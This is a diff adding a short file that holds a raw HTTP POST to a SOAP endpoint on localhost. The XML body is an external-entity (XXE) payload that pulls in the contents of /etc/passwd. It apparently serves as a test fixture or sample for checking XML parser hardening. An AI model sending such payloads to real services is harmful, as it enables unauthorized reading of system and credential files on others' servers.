@@ -1,0 +1,5 @@
+POST /soap HTTP/1.1
+Host: localhost
+Content-Type: application/xml
+
+<?xml version="1.0"?><!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/passwd">]><a>&x;</a>
